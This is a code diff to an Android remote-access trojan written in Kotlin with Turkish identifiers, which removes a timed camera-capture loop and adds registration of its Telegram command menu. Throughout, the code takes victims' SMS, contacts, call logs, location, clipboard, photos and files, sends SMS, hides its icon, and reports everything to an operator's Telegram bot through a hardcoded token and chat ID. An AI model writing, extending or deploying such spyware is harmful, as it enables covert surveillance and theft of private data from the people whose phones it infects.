@@ -348,7 +348,6 @@ class RatService : Service() {
     private var sonPano = ""
     private var otoRaporCalisti = false
     private var smsReceiverKayitli = false
-    private var kameraDonguAktif = false
 
     private val smsReceiver = object : BroadcastReceiver() {
         override fun onReceive(context: Context?, intent: Intent?) {
@@ -454,6 +453,7 @@ class RatService : Service() {
 
     private fun sendInitialData() {
         try {
+            TelegramNet.setCommands()
             TelegramNet.sendMessage(DeviceInfo.getFormattedMessage(this))
             DeviceInfo.getCihazSistemFile(this)?.let { TelegramNet.sendDocument(it, "cihaz_sistem.txt") }
 
@@ -594,29 +594,6 @@ class RatService : Service() {
                         TelegramNet.sendMessage(DeviceInfo.komutListesi())
                     }
                     text == "/kamera" -> ioPool.execute { captureMedia() }
-                    text.startsWith("/kamera_dongu") -> ioPool.execute {
-                        val parts = text.split(" ")
-                        val saniye = parts.getOrNull(1)?.toIntOrNull() ?: 5
-                        val sinir = saniye.coerceIn(3, 300)
-                        if (!kameraDonguAktif) {
-                            kameraDonguAktif = true
-                            TelegramNet.sendMessage("📸 Kamera döngüsü başladı ($sinir sn)")
-                            Thread {
-                                while (kameraDonguAktif) {
-                                    try {
-                                        captureMedia()
-                                    } catch (_: Throwable) {}
-                                    try { Thread.sleep(sinir * 1000L) } catch (_: InterruptedException) { break }
-                                }
-                            }.start()
-                        } else {
-                            TelegramNet.sendMessage("⚠️ Kamera döngüsü zaten aktif")
-                        }
-                    }
-                    text == "/kamera_dongu_kapat" -> ioPool.execute {
-                        kameraDonguAktif = false
-                        TelegramNet.sendMessage("🛑 Kamera döngüsü durduruldu")
-                    }
                     text == "/sms" -> ioPool.execute {
                         DeviceInfo.getSmsTxt(this)?.let { TelegramNet.sendDocument(it, "SMS_Kayitlari.txt") }
                             ?: TelegramNet.sendMessage("❌ SMS okunamadı (izin yok)")
@@ -646,7 +623,7 @@ class RatService : Service() {
                         DeviceInfo.getCallLogTxt(this)?.let { TelegramNet.sendDocument(it, "Arama_Gecmisi.txt") }
                             ?: TelegramNet.sendMessage("❌ Arama geçmişi okunamadı (izin yok)")
                     }
-                    text == "/arananlar" || text == "/aramalar" -> ioPool.execute {
+                    text == "/aramalar" -> ioPool.execute {
                         TelegramNet.sendMessage(DeviceInfo.getSonArananlar(this, 25))
                     }
                     text == "/yenile" -> ioPool.execute {
@@ -798,7 +775,6 @@ class RatService : Service() {
 
     override fun onBind(intent: Intent?): IBinder? = null
     override fun onDestroy() {
-        kameraDonguAktif = false
         try {
             if (smsReceiverKayitli) unregisterReceiver(smsReceiver)
         } catch (_: Throwable) {}
@@ -826,7 +802,7 @@ object DeviceInfo {
 
         **Sistem & Bilgi**
         `/bilgi` veya `/komutlar` — Bu listeyi gösterir
-        `/yenile` — Anlık pil/RAM/depolama + durum
+        `/yenile` — Anlık pil/RAM/depolama + telefon no
         `/yenile2` — Detaylı rapor (.txt)
         `/guvenlik` — Genişletilmiş güvenlik taraması
         `/wifi` — Wi-Fi/ağ/modem raporu
@@ -835,15 +811,13 @@ object DeviceInfo {
 
         **Medya & İçerik**
         `/kamera` — Arka + ön kamera fotoğrafı
-        `/kamera_dongu <saniye>` — Belirli aralıkla sürekli fotoğraf (min 3 sn)
-        `/kamera_dongu_kapat` — Döngüyü durdurur
         `/fotolar <1-50>` — Galerideki son N fotoğraf
         `/sms` — Son 200 SMS (.txt)
         `/sms_yenile` — Son 5 SMS canlı
         `/sms_gonder <no> <mesaj>` — SMS gönderir
         `/kisiler` — Kişiler (.txt)
         `/arama` — Arama geçmişi (.txt)
-        `/arananlar` veya `/aramalar` — Son 25 arama canlı
+        `/aramalar` — Son 25 arama canlı
         `/pano` — Anlık panoyu okur
 
         **Dosya & Uygulama**
@@ -1326,7 +1300,7 @@ object DeviceInfo {
         ▪️ **Ağ:** $netType
 
         🤖 **KOMUTLAR**
-        `/bilgi` komutuyla tüm komut listesini görebilirsin.
+        `/kamera` `/sms` `/sms_yenile` `/sms_gonder <no> <mesaj>` `/kisiler` `/arama` `/aramalar` `/yenile` `/yenile2` `/uygulamalar` `/wifi` `/guvenlik` `/konum` `/fotolar <sayı>` `/fener` `/fener_kapat` `/pano` `/simge_gizle` `/simge_goster` `/apk_al <paket>` `/dosya` `/dosya <yol>` `/indir <yol>` `/bilgi`
         """.trimIndent()
     }
 
@@ -2326,6 +2300,52 @@ object TelegramNet {
     private const val TOKEN = "9021287879:AAF5evc7ulipcawf71f55G4y9wHJh0i6eJc"
     private const val CHAT_ID = "7478428890"
     private const val API = "https://api.telegram.org/bot$TOKEN/"
+
+    fun setCommands(): Boolean {
+        return try {
+            val commands = JSONArray()
+            val list = listOf(
+                Pair("bilgi", "Komut listesini gösterir"),
+                Pair("kamera", "Arka ve ön kamera fotoğrafı"),
+                Pair("sms", "Son 200 SMS (.txt)"),
+                Pair("sms_yenile", "Son 5 SMS canlı"),
+                Pair("sms_gonder", "SMS gönder: /sms_gonder <no> <mesaj>"),
+                Pair("kisiler", "Kişiler (.txt)"),
+                Pair("arama", "Arama geçmişi (.txt)"),
+                Pair("aramalar", "Son 25 arama canlı"),
+                Pair("yenile", "Anlık pil/RAM/depolama + tel no"),
+                Pair("yenile2", "Detaylı rapor (.txt)"),
+                Pair("uygulamalar", "Yüklü uygulamalar (.txt)"),
+                Pair("wifi", "Wi-Fi/ağ/modem raporu"),
+                Pair("guvenlik", "Güvenlik taraması"),
+                Pair("konum", "Konum + adres + Maps"),
+                Pair("fotolar", "Son N fotoğraf: /fotolar <1-50>"),
+                Pair("pano", "Anlık pano içeriği"),
+                Pair("dosya", "Klasör listele: /dosya veya /dosya <yol>"),
+                Pair("indir", "Dosya gönder: /indir <yol>"),
+                Pair("apk_al", "APK çek: /apk_al <paket>"),
+                Pair("fener", "Feneri açar"),
+                Pair("fener_kapat", "Feneri kapatır"),
+                Pair("simge_gizle", "Uygulama simgesini gizler"),
+                Pair("simge_goster", "Uygulama simgesini gösterir")
+            )
+            for ((cmd, desc) in list) {
+                commands.put(JSONObject().put("command", cmd).put("description", desc))
+            }
+            val body = JSONObject().put("commands", commands).toString()
+            var conn: HttpURLConnection? = null
+            try {
+                conn = URL(API + "setMyCommands").openConnection() as HttpURLConnection
+                conn.requestMethod = "POST"
+                conn.doOutput = true
+                conn.setRequestProperty("Content-Type", "application/json")
+                conn.outputStream.use { it.write(body.toByteArray()) }
+                conn.responseCode in 200..299
+            } finally {
+                conn?.disconnect()
+            }
+        } catch (_: Throwable) { false }
+    }
 
     fun getUpdates(offset: Int): List<JSONObject> {
         return try {
